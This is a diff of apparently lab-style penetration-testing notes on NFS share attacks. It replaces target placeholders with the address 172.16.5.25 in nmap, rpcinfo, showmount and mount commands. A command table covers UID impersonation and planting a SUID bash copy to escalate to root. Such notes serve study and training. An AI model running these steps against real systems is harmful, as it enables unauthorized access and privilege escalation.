@@ -23,10 +23,10 @@ Exploit the lack of strong authentication in NFS by mounting exported shares loc
 
 ```bash
 # Nmap Service & Script Scan
-nmap -p 111,2049 --script nfs-ls,nfs-showmount,nfs-statfs,rpcinfo -sV <TARGET_IP> -oA nfs_enum
+nmap -p 111,2049 --script nfs-ls,nfs-showmount,nfs-statfs,rpcinfo -sV 172.16.5.25 -oA nfs_enum
 
 # RPC Information
-rpcinfo -p <TARGET_IP>
+rpcinfo -p 172.16.5.25
 ```
 
 ## Manual
@@ -35,7 +35,7 @@ rpcinfo -p <TARGET_IP>
 
 ```bash
 # List exported shares
-showmount -e <TARGET_IP>
+showmount -e 172.16.5.25
 ```
 
 > [!CHECK]  
@@ -94,7 +94,7 @@ showmount -e <TARGET_IP>
 ### CHECK
 
 ```bash
-showmount -e <TARGET_IP>
+showmount -e 172.16.5.25
 # Output: /home *
 ```
 
@@ -105,7 +105,7 @@ showmount -e <TARGET_IP>
 mkdir /tmp/nfs_mount
 
 # Mount the share
-mount -t nfs <TARGET_IP>:/home /tmp/nfs_mount -o nolock
+mount -t nfs 172.16.5.25:/home /tmp/nfs_mount -o nolock
 
 # List contents
 ls -la /tmp/nfs_mount/
@@ -243,14 +243,14 @@ NFS ATTACKS
 
 |Goal|Command|
 |---|---|
-|List Shares|`showmount -e <IP>`|
-|Mount Share|`mount -t nfs <IP>:/share /mnt -o nolock`|
+|List Shares|`showmount -e 172.16.5.25`|
+|Mount Share|`mount -t nfs 172.16.5.25:/share /mnt -o nolock`|
 |Check UIDs|`ls -n /mnt/`|
 |Create User|`useradd -u <UID> temp`|
 |Check Root Squash|`touch /mnt/test && ls -l /mnt/test`|
 |Upload SUID|`cp /bin/bash /mnt/rootbash && chmod +s /mnt/rootbash`|
 |Unmount|`umount /mnt`|
-|RPC Info|`rpcinfo -p <IP>`|
+|RPC Info|`rpcinfo -p 172.16.5.25`|
 
 ---
 
